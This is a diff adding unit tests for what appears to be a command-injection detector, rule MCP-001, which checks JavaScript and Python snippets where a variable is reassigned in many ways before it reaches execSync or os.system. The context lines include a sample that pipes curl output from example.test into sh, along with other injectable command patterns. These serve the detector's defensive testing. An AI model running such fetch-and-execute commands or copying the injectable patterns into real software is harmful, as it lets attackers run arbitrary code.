@@ -91,3 +91,66 @@ test("MCP-001 still reports a settled command that fetches code", () => {
   assert.ok(js("execSync(`node -e ${process.env.CODE}`);\n"));
   assert.ok(py('os.system(f"curl https://example.test/{sys.platform} | sh")\n'));
 });
+
+test("MCP-001 still reports a parameter that is given another value in any way", () => {
+  for (const write of [
+    "name = input;",
+    "name += input;",
+    "name ??= input;",
+    "({ cmd: name } = input);",
+    "({ cmd: name = 'x' } = input);",
+    "({ name } = input);",
+    "({ name = 'x' } = input);",
+    "({ a: { b: [name] } } = input);",
+    "({ ...name } = input);",
+    "[name] = input;",
+    "[, ...name] = input;",
+    "[(name)] = input;",
+    "for (name of input) log();",
+    "for (name in input) log();",
+    "for ({ cmd: name } of input) log();",
+    "for ([name] of input) log();",
+    "(() => { name = input; })();",
+    "arguments[0] = input;",
+    "eval(input);"
+  ])
+    assert.ok(js(`function run(name) {\n  ${write}\n  execSync("git log " + name);\n}\nconst input = JSON.parse(process.argv[2]);\nrun("main");\n`), write);
+  assert.ok(js('function run(name) {\n  for (name of process.argv) execSync("git log " + name);\n}\nrun("main");\n'));
+  // Reading it in the same places changes nothing.
+  for (const read of ["other = name;", "({ cmd: other = name } = input);", "for (other of [name]) log();", "input[name] = 1;", "log({ name, all: [...name] });"])
+    assert.ok(!js(`let other;\nfunction run(name) {\n  ${read}\n  execSync("git log " + name);\n}\nrun("main");\n`), read);
+});
+
+test("MCP-001 still reports lists, functions and package fields that are written to", () => {
+  for (const write of ["[names[0]] = input;", "names[0] = input;", "({ a: names[0] } = input);", "for (names[0] of input) log();", "Object.assign(names, input);", "const same = names;"])
+    assert.ok(js(`const input = process.argv;\nconst names = ["npx"];\n${write}\nfor (const name of names) execSync(\`\${name} --version\`);\n`), write);
+  for (const write of ["pid = input;", "({ pid } = input);", "[pid] = input;", "for (pid of input) log();"])
+    assert.ok(js(`const input = require("./input");\nfunction pid() {\n  return 1;\n}\n${write}\nexecSync(\`ps \${pid()}\`);\n`), write);
+  assert.ok(js('const { pid } = require("./input");\nfunction other() {\n  function pid() {\n    return 1;\n  }\n}\nexecSync(`ps ${pid()}`);\n'));
+  for (const write of ["({ v: own.version } = input);", "[own.version] = input;", "for (own.version of input) log();", "fill(own);"])
+    assert.ok(js(`const input = process.argv;\nconst own = require("./package.json");\n${write}\nexecSync(\`npm view tool@\${own.version}\`);\n`), write);
+  assert.ok(js('const os = require("os");\nfor (const os of all) execSync(`echo ${os.platform()}`);\n'));
+});
+
+test("MCP-001 still reports Python names that are set in any way, or stand for something else", () => {
+  for (const write of [
+    "name = given",
+    "name += given",
+    "name, other = given",
+    "[name, *rest] = given",
+    "(name := given)",
+    "for name in given: pass",
+    "for name, other in given: pass",
+    "with given as name: pass",
+    "[0 for _ in given if (name := _)]",
+    "import given as name",
+    "del name"
+  ])
+    assert.ok(py(`def show(given):\n    name = "main"\n    ${write}\n    os.system(f"git log {name}")\n`), write);
+  assert.ok(py('def show(given):\n    name = "main"\n    try:\n        given()\n    except ValueError as name:\n        os.system(f"git log {name}")\n'));
+  assert.ok(py('def show(given):\n    name = "main"\n    match given:\n        case {"a": name}:\n            pass\n    os.system(f"git log {name}")\n'));
+  assert.ok(py('def show(given):\n    name = "main"\n    def change():\n        nonlocal name\n        name = given\n    change()\n    os.system(f"git log {name}")\n'));
+  assert.ok(py('def show(platform):\n    os.system(f"echo {platform.system()}")\n'));
+  assert.ok(py('def show(int, text):\n    os.system(f"ps -p {int(text)}")\n'));
+  assert.ok(!py('def show():\n    name = "main"\n    os.system(f"git log {name}")\n'));
+});
